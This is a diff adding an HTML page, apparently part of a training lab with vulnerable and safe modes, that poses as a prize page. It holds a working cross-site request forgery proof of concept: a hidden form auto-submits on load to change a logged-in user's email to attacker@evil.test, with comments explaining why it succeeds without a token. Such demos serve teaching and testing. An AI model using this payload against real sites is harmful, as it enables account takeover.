@@ -1,0 +1,17 @@
+<!doctype html>
+<html lang="en">
+<head><meta charset="utf-8"><title>Win a free gadget!</title>
+<style>body{font-family:system-ui;max-width:600px;margin:40px auto;padding:0 20px}</style></head>
+<body>
+  <h1>🎉 You won a free gadget!</h1>
+  <p>Claim your prize… (nothing here is real — this page stands in for a malicious site the
+     victim opens while logged in to VoltVault).</p>
+  <!-- The attack: a hidden form auto-submits a cross-site POST. The browser attaches the
+       victim's session cookie automatically. With no CSRF token checked (vulnerable mode),
+       the server accepts it. In safe mode the missing token makes it fail. -->
+  <form id="csrf" action="http://127.0.0.1:5000/account/profile" method="POST">
+    <input type="hidden" name="email" value="attacker@evil.test">
+  </form>
+  <script>document.getElementById('csrf').submit();</script>
+</body>
+</html>
